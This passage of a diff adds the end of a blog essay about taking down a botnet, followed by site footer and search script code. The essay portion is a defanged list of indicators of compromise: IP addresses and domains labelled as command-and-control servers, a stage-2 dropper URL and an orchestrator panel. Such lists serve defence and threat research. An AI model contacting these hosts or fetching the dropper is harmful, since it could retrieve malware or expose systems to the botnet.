+<li>185[.]212[.]44[.]209 (C2 level_1)</li>
+<li>195[.]123[.]237[.]123 (C2 level_1)</li>
+<li>185[.]158[.]251[.]173 (General Netwok DB)</li>
+<li>185[.]183[.]162[.]92 (Orchestrator CPANEL)</li>
+</ul>
+<p><strong>Involved Domains</strong>:</p>
+<ul>
+<li><a href="https://englandlistings%5B.%5Dcom/pagverd75.php">https://englandlistings[.]com/pagverd75.php</a> (Dropper Stage 2)</li>
+<li><a href="https://pool%5B.%5Djfklandscape%5B.%5Dcom">https://pool[.]jfklandscape[.]com</a> (C2 level_1)</li>
+<li><a href="https://pool%5B.%5Dthefutureiskids%5B.%5Dcom">https://pool[.]thefutureiskids[.]com</a> (C2 level_1)</li>
+<li><a href="https://next%5B.%5Dgardenforyou%5B.%5Dorg">https://next[.]gardenforyou[.]org</a> (C2 level_1)</li>
+<li><a href="https://1000numbers%5B.%5Dcom">https://1000numbers[.]com</a> (C2 level_1)</li>
+<li><a href="https://batterygator%5B.%5Dcom">https://batterygator[.]com</a> (C2 level_1)</li>
+<li><a href="https://beard-style%5B.%5Dcom">https://beard-style[.]com</a> (C2 level_1)</li>
+<li><a href="https://pomidom%5B.%5Dcom">https://pomidom[.]com</a> (C2 level_1)</li>
+<li></li>
+<li><a href="https://upsvarizones.space/">https://upsvarizones.space/</a> (C2 level_1)</li>
+<li><a href="https://romanikustop.space/">https://romanikustop.space/</a> (C2 level_1)</li>
+<li><a href="https://sssloop.host/">https://sssloop.host/</a> (C2 level_1)</li>
+<li><a href="https://sssloop.space/">https://sssloop.space/</a> (C2 level_1)</li>
+<li><a href="https://securitytransit.site/">https://securitytransit.site/</a> (Orchestrator CPANEL)</li>
+</ul>
+<p>*Actually it was not the whole network, a couple of external systems were investigated as well.</p>
+</div> <footer id="citation" style="margin-top: 44px; padding-top: 22px; border-top: 1px solid var(--rule);"> <div class="abstract-label">§ Citation &amp; Archival Provenance</div> <div class="bibtex-box">@misc{ramilli2018hacking,
+  title = {Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy},
+  author = {Marco Ramilli},
+  year = {2018},
+  howpublished = {\url{https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy}},
+  note = {The Living Codex — marcoramilli.com}
+}</div> <div style="margin-top: 14px; font-family: var(--mono); font-size: 11.5px;"> <a href="/essays">← Back to Essays &amp; Monographs</a> </div> </footer> </article>   </main> <aside class="margin-col" data-pagefind-ignore> <div class="sidenote"> <span class="sidenote-num">§ PROVENANCE</span>
+Authored by <strong>Marco Ramilli, Ph.D.</strong><br>
+Classification: Historical Field Note<br>
+Canonical URI: <code>/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy</code> </div>  </aside> </div> <footer class="codex-footer" data-pagefind-ignore> <div class="footer-colophon-left"> <a href="/" class="footer-colophon-seal" title="Marco Ramilli — MR Ex-Libris Colophon" aria-label="Marco Ramilli Home"> <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 135 143" width="15" height="15" aria-hidden="true"> <path d="M63.8869 21.4264C67.1083 14.3751 70.3248 7.32377 73.5462 0.272461C82.6621 0.380115 91.778 0.487768 100.899 0.600315C117.818 8.24372 129.108 24.6854 130.097 43.1235C131.057 61.0723 122.107 78.2088 106.793 87.7899C115.938 105.954 125.079 124.113 134.224 142.277H109.476C101.589 125.063 93.702 107.853 85.815 90.6379H60.8516L72.3566 68.29L95.8023 68.0747C105.466 64.4536 111.88 55.2981 111.865 45.2912C111.846 34.3301 104.115 24.5092 93.09 21.7494C83.3573 21.6417 73.6246 21.534 63.8918 21.4215L63.8869 21.4264Z" fill="currentColor"></path> <path d="M19.3586 141.849H0.460938V0.272461H19.3586C29.5784 20.9861 39.8029 41.6998 50.0227 62.4134C47.4593 69.7819 44.896 77.1456 42.3326 84.5141C34.6425 70.0998 26.9523 55.6855 19.2574 41.2711C19.2911 74.7954 19.3249 108.32 19.3586 141.849Z" fill="currentColor"></path> </svg> </a> <span class="footer-colophon-divider" aria-hidden="true"></span> <div> <span>© 2007–2027 MARCO RAMILLI, PH.D. · EDITION 7A (THE LIVING CODEX)</span> <span style="margin-left: 10px;">
+· <a href="/rss.xml">RSS 2.0</a> </span> </div> </div> <div class="footer-socials" aria-label="Verified Social Channels & Live Audience"> <a href="https://x.com/Marco_Ramilli" target="_blank" rel="noopener noreferrer" class="social-pill" id="footer-x-link" title="Follow Marco Ramilli on X"> <span>𝕏 @Marco_Ramilli</span> <span class="follower-count" id="footer-x-followers">4.43K FOLLOWERS</span> </a> <a href="https://www.linkedin.com/in/marcoramilli" target="_blank" rel="noopener noreferrer" class="social-pill" id="footer-li-link" title="Connect with Marco Ramilli on LinkedIn"> <span>IN /in/marcoramilli</span> <span class="follower-count" id="footer-li-followers">20.1K FOLLOWERS</span> </a> </div> </footer> </div> <!-- Cmd+K Instant Codex Search Modal (Pagefind + Live Dev Fallback) --> <div class="search-backdrop" id="search-backdrop" aria-hidden="true" data-pagefind-ignore> <div class="search-modal" role="dialog" aria-modal="true" aria-label="Search The Living Codex"> <div style="display:flex;justify-content:space-between;align-items:baseline;margin-bottom:10px;"> <span class="abstract-label" style="margin-bottom:0;">§ Search Across 803 Essays &amp; Papers</span> <button type="button" id="close-search-btn" style="background:none;border:none;font-family:var(--mono);font-size:11px;cursor:pointer;color:var(--muted);">
+[ESC]
+</button> </div> <input type="search" id="codex-search-input" class="search-input" placeholder="Search titles, malware, ROP, HTTPS, provenance, philosophy…" autocomplete="off"> <div id="codex-search-results"> <p style="font-family:var(--mono);font-size:11.5px;color:var(--muted);">
+Type at least 2 characters to search 18+ years of writing and academic publications.
+</p> </div> </div> </div> <script>
+      (() => {
+        // Auto-refresh live X & LinkedIn follower counters from /data/socials.json
+        fetch('/data/socials.json', { cache: 'no-cache' })
+          .then((r) => (r.ok ? r.json() : null))
+          .then((d) => {
+            if (!d) return;
+            const xEl = document.getElementById('footer-x-followers');
+            const liEl = document.getElementById('footer-li-followers');
+            const topX = document.getElementById('top-x-followers');
+            const topLi = document.getElementById('top-li-followers');
+            if (xEl && d.x_followers) xEl.textContent = `${d.x_followers} FOLLOWERS`;
+            if (liEl && d.linkedin_followers) liEl.textContent = `${d.linkedin_followers} FOLLOWERS`;
+            if (topX && d.x_followers) topX.textContent = d.x_followers;
+            if (topLi && d.linkedin_followers) topLi.textContent = d.linkedin_followers;
+          })
+          .catch(() => {});
+
+        const backdrop = document.getElementById('search-backdrop');
+        const openBtn = document.getElementById('open-search-btn');
+        const closeBtn = document.getElementById('close-search-btn');
+        const input = document.getElementById('codex-search-input');
+        const resultsBox = document.getElementById('codex-search-results');
+
+        let pagefind = null;
+        let fallbackIndex = null;
+        let searchInitialized = false;
+
+        async function initSearchEngine() {
+          if (searchInitialized) return;
+          searchInitialized = true;
+          try {
+            const pfPath = '/pagefind/pagefind.js';
+            pagefind = await import(/* @vite-ignore */ pfPath);
+            await pagefind.init();
+          } catch {
+            try {
+              const res = await fetch('/api/search-index.json');
+              if (res.ok) fallbackIndex = await res.json();
+            } catch {
+              fallbackIndex = [];
+            }
+          }
+        }
+
+        function openModal() {
+          backdrop.classList.add('open');
+          backdrop.setAttribute('aria-hidden', 'false');
+          initSearchEngine();
+          setTimeout(() => input && input.focus(), 20);
+        }
+
+        function closeModal() {
+          backdrop.classList.remove('open');
+          backdrop.setAttribute('aria-hidden', 'true');
+        }
+
+        openBtn?.addEventListener('click', openModal);
+        closeBtn?.addEventListener('click', closeModal);
+        backdrop?.addEventListener('click', (e) => {
+          if (e.target === backdrop) closeModal();
+        });
+
+        document.addEventListener('keydown', (e) => {
+          if ((e.metaKey || e.ctrlKey) && e.key.toLowerCase() === 'k') {
+            e.preventDefault();
+            if (backdrop.classList.contains('open')) closeModal();
+            else openModal();
+          } else if (e.key === 'Escape' && backdrop.classList.contains('open')) {
+            closeModal();
+          }
+        });
+
+        input?.addEventListener('input', async () => {
+          const q = input.value.trim();
+          if (q.length < 2) {
+            resultsBox.innerHTML =
+              '<p style="font-family:var(--mono);font-size:11.5px;color:var(--muted);">Type at least 2 characters to search.</p>';
+            return;
+          }
+          await initSearchEngine();
+
+          if (pagefind) {
+            const search = await pagefind.search(q);
+            const top = await Promise.all(search.results.slice(0, 14).map((r) => r.data()));
+            if (!top.length) {
+              resultsBox.innerHTML =
+                '<p style="font-family:var(--mono);font-size:11.5px;color:var(--muted);">No matching entries in corpus.</p>';
+              return;
+            }
+            resultsBox.innerHTML = top
+              .map(
+                (item) => `
+              <a class="search-hit" href="${item.url}">
+                <strong>${item.meta?.title || item.url}</strong>
+                <small>${item.excerpt || ''}</small>
+              </a>`
+              )
+              .join('');
+            return;
+          }
+
+          if (Array.isArray(fallbackIndex)) {
+            const terms = q.toLowerCase().split(/\s+/);
+            const hits = fallbackIndex
+              .filter((item) => {
+                const hay = `${item.title} ${item.meta} ${item.abstract}`.toLowerCase();
+                return terms.every((t) => hay.includes(t));
+              })
+              .slice(0, 16);
+
+            if (!hits.length) {
+              resultsBox.innerHTML =
+                '<p style="font-family:var(--mono);font-size:11.5px;color:var(--muted);">No matching entries in corpus.</p>';
+              return;
+            }
+            resultsBox.innerHTML = hits
+              .map(
+                (h) => `
+              <a class="search-hit" href="${h.url}">
+                <strong>${h.isDraft ? '[LOCAL DRAFT] ' : ''}${h.title}</strong>
+                <small>${h.meta} — ${h.abstract.slice(0, 145)}…</small>
+              </a>`
+              )
+              .join('');
+          }
+        });
+      })();
+    </script> </body> </html>
